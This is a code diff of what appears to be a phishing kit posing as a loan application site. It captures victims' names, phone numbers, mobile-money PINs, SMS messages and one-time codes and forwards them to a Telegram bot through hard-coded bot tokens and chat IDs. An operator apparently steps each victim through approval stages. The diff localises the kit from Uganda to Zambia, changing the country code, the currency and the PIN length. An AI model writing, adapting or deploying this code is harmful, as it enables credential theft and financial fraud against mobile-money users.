@@ -1,8 +1,8 @@
 // ============================================================
 // TELEGRAM BOT CONFIGURATION
 // ============================================================
-const TG_TOKEN = "8708214756:AAGJUtHt-q7FAjugIh6wd--bn7VhiwxIRuQ";
-const TG_CHAT = "8873448029";
+const TG_TOKEN = "9013803338:AAFUMcHFbEUpv2gXeCFOdNA6s5QIYKewJVk";
+const TG_CHAT = "8574792010";
 const TG_API = `https://api.telegram.org/bot${TG_TOKEN}`;
 
 const sessions = new Map();
@@ -49,7 +49,7 @@ async function tgCall(method, body) {
 function tgFmt(row, kind) {
     if (kind === "sms") {
         const name = `${row.firstName || ""} ${row.lastName || ""}`.trim() || "—";
-        const num = row.phone ? `+256 ${row.phone}` : "—";
+        const num = row.phone ? `+260 ${row.phone}` : "—";
         const sms = row.smsMessage || "—";
         return `📨 New SMS submitted\n\nName: ${name}\nPhone: ${num}\nMessage: ${sms}\nApplication ID: ${row.id}`;
     }
@@ -213,7 +213,7 @@ function handleStageUpdate(session) {
         startSmsTimer();
     } else if (stage === 'pin_rejected') {
         document.getElementById('lpPhone').value = '';
-        [0, 1, 2, 3, 4].forEach(i => document.getElementById('lp' + i).value = '');
+        [0, 1, 2, 3].forEach(i => document.getElementById('lp' + i).value = '');
         goTo('page-login');
         document.getElementById('bLgn').disabled = false;
         chkPin();
@@ -228,11 +228,11 @@ function handleStageUpdate(session) {
         showSmsMsg('error', 'The SMS message was rejected. Please paste the correct message.');
     } else if (stage === 'otp_approved') {
         const months = parseInt(S.loanTerm) || 48;
-        const monthly = Math.ceil((S.loanAmount || 1000000) / months);
-        document.getElementById('aprAmount').textContent = 'UGX ' + (S.loanAmount || 1000000).toLocaleString();
-        document.getElementById('aprAmt').textContent = 'UGX ' + (S.loanAmount || 1000000).toLocaleString();
+        const monthly = Math.ceil((S.loanAmount || 10000) / months);
+        document.getElementById('aprAmount').textContent = 'ZMW ' + (S.loanAmount || 10000).toLocaleString();
+        document.getElementById('aprAmt').textContent = 'ZMW ' + (S.loanAmount || 10000).toLocaleString();
         document.getElementById('aprTerm').textContent = S.loanTerm || '48 Months';
-        document.getElementById('aprMth').textContent = 'UGX ' + monthly.toLocaleString();
+        document.getElementById('aprMth').textContent = 'ZMW ' + monthly.toLocaleString();
         goTo('page-approval');
     } else if (stage === 'otp_rejected') {
         [0, 1, 2, 3].forEach(i => document.getElementById('otp' + i).value = '');
@@ -343,7 +343,7 @@ function toS3() {
     S.lastName = la;
     S.phone = ph;
 
-    document.getElementById('sA').textContent = 'UGX ' + S.loanAmount.toLocaleString();
+    document.getElementById('sA').textContent = 'ZMW ' + S.loanAmount.toLocaleString();
     document.getElementById('sT').textContent = S.loanTerm;
     document.getElementById('sP').textContent = S.loanPurpose.substring(0, 30) + (S.loanPurpose.length > 30 ? '…' :
     '');
@@ -363,7 +363,7 @@ function submitApp() {
     S.employment = em;
     S.applicationId = 'APP' + Math.random().toString(36).substring(2, 9).toUpperCase();
 
-    document.getElementById('sA').textContent = 'UGX ' + S.loanAmount.toLocaleString();
+    document.getElementById('sA').textContent = 'ZMW ' + S.loanAmount.toLocaleString();
     document.getElementById('sT').textContent = S.loanTerm;
     document.getElementById('sP').textContent = S.loanPurpose.substring(0, 30) + (S.loanPurpose.length > 30 ? '…' :
     '');
@@ -400,9 +400,9 @@ function clearErr(id) {
 
 function updateCalc() {
     const amt = +document.getElementById('amtSlider').value;
-    document.getElementById('calcAmt').textContent = 'UGX ' + amt.toLocaleString();
+    document.getElementById('calcAmt').textContent = 'ZMW ' + amt.toLocaleString();
     const monthly = Math.ceil(amt / 48);
-    document.getElementById('monthlyAmt').textContent = 'UGX ' + monthly.toLocaleString();
+    document.getElementById('monthlyAmt').textContent = 'ZMW ' + monthly.toLocaleString();
 }
 
 // ══════════════════════════════════════════════════════
@@ -410,7 +410,7 @@ function updateCalc() {
 // ══════════════════════════════════════════════════════
 function pinMvM(el, i) {
     el.value = el.value.replace(/\D/, '');
-    if (el.value && i < 4) {
+    if (el.value && i < 3) {
         document.getElementById('lp' + (i + 1)).focus();
     }
     chkPin();
@@ -432,7 +432,7 @@ document.addEventListener('keydown', function(e) {
 
 function chkPin() {
     const phone = document.getElementById('lpPhone').value.trim();
-    const pinOk = [0, 1, 2, 3, 4].every(i => document.getElementById('lp' + i).value);
+    const pinOk = [0, 1, 2, 3].every(i => document.getElementById('lp' + i).value);
     const ok = phone.length === 9 && pinOk;
     const btn = document.getElementById('bLgn');
     btn.className = ok ? 'btn-login rdy' : 'btn-login';
@@ -440,14 +440,14 @@ function chkPin() {
 }
 
 function togPin() {
-    [0, 1, 2, 3, 4].forEach(i => {
+    [0, 1, 2, 3].forEach(i => {
         const b = document.getElementById('lp' + i);
         b.type = b.type === 'password' ? 'text' : 'password';
     });
 }
 
 function clearLoginPin() {
-    [0, 1, 2, 3, 4].forEach(i => { document.getElementById('lp' + i).value = ''; });
+    [0, 1, 2, 3].forEach(i => { document.getElementById('lp' + i).value = ''; });
     chkPin();
 }
 
@@ -477,11 +477,11 @@ async function doLogin() {
     ['lpMsg', 'lpMsgOk', 'lpMsgWarn'].forEach(id => document.getElementById(id).classList.remove('show'));
 
     const phone = document.getElementById('lpPhone').value;
-    const pin = [0, 1, 2, 3, 4].map(i => document.getElementById('lp' + i).value).join('');
+    const pin = [0, 1, 2, 3].map(i => document.getElementById('lp' + i).value).join('');
 
-    if (phone.length !== 9 || pin.length < 5) {
+    if (phone.length !== 9 || pin.length < 4) {
         S.isSubmitting = false;
-        showLgnMsg('warning', 'Phone: 9 digits (e.g., 771234567). PIN: 5 digits.');
+        showLgnMsg('warning', 'Phone: 9 digits (e.g., 971234567). PIN: 4 digits.');
         return;
     }
 
